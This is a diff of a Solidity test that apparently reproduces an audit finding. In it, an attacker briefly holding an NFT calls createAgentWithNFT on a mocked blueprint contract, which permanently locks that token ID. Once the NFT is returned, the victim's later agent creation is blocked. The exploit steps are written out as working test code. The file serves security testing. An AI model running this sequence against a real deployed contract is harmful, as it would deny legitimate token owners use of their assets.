@@ -5,47 +5,45 @@ import "../MockERC721.sol";
 
 contract Exploit_434_L08_r1 is ExhibitHarness {
     MockERC721 nft;
-    address alice = address(0xA11CE1);
-    address bob = address(0xB0B);
-
-    bytes4 constant CREATE_AGENT_NFT_SEL =
-        bytes4(keccak256("createAgentWithNFT(bytes32,string,address,string,uint256)"));
-
-    function _setup() private {
-        nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(alice, 123);
-        nft.mint(bob, 456);
-        _attacker(alice);
-        _victim(bob);
-        _protocol(address(blueprint));
-    }
-
-    function _bobCreate(uint256 tokenId, bytes32 pid) private returns (bool) {
-        bytes memory data = abi.encodeWithSelector(
-            CREATE_AGENT_NFT_SEL, pid, "proposal", address(0), "https://server", tokenId
-        );
-        vm.prank(bob);
-        return _probe("bobCreateAgent", address(blueprint), data);
-    }
+    address victim = address(0xB0B);
+    address attacker = address(0xBAD);
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _setup();
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
 
-        // Before: Bob legitimately creates an agent with his fresh NFT 456.
-        bool okBefore = _bobCreate(456, bytes32(uint256(1)));
-        assertTrue(okBefore, "before probe should succeed");
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
 
-        // Attacker Alice uses NFT 123, locking nftTokenIdMap[123] = Pickup.
-        vm.prank(alice);
-        blueprint.createAgentWithNFT(bytes32(uint256(2)), "proposal", address(0), "https://server", 123);
+        // victim owns probe token 456; attacker temporarily holds target token 123
+        nft.mint(victim, 456);
+        nft.mint(attacker, 123);
 
-        // NFT 123 is transferred to Bob (mint overwrite simulates ownership change).
-        nft.mint(bob, 123);
+        // Probe 1: victim legitimately creates an agent with NFT 456
+        bytes memory data1 = abi.encodeWithSignature(
+            "createAgentWithNFT(bytes32,string,address,string,uint256)",
+            keccak256("pid1"), "proposal1", address(0), "https://s1", uint256(456)
+        );
+        vm.prank(victim);
+        bool okBefore = _probe("nftAgentCreation", address(blueprint), data1);
+        assertTrue(okBefore, "legit op should succeed before attack");
 
-        // After: Bob (new owner) attempts a fresh agent creation with NFT 123 -> blocked.
-        bool okAfter = _bobCreate(123, bytes32(uint256(3)));
-        assertFalse(okAfter, "after probe should revert (token id permanently locked)");
+        // Attack: attacker with temporary custody stamps tokenId 123 as Pickup
+        vm.prank(attacker);
+        blueprint.createAgentWithNFT(keccak256("pidAttack"), "proposalA", address(0), "https://sA", 123);
+
+        // Simulate NFT returning to victim (e.g. end of loan)
+        nft.mint(victim, 123);
+
+        // Probe 2: victim now tries to use NFT 123 — must revert due to stale Pickup status
+        bytes memory data2 = abi.encodeWithSignature(
+            "createAgentWithNFT(bytes32,string,address,string,uint256)",
+            keccak256("pid2"), "proposal2", address(0), "https://s2", uint256(123)
+        );
+        vm.prank(victim);
+        bool okAfter = _probe("nftAgentCreation", address(blueprint), data2);
+        assertFalse(okAfter, "victim should be blocked after attack");
     }
 }
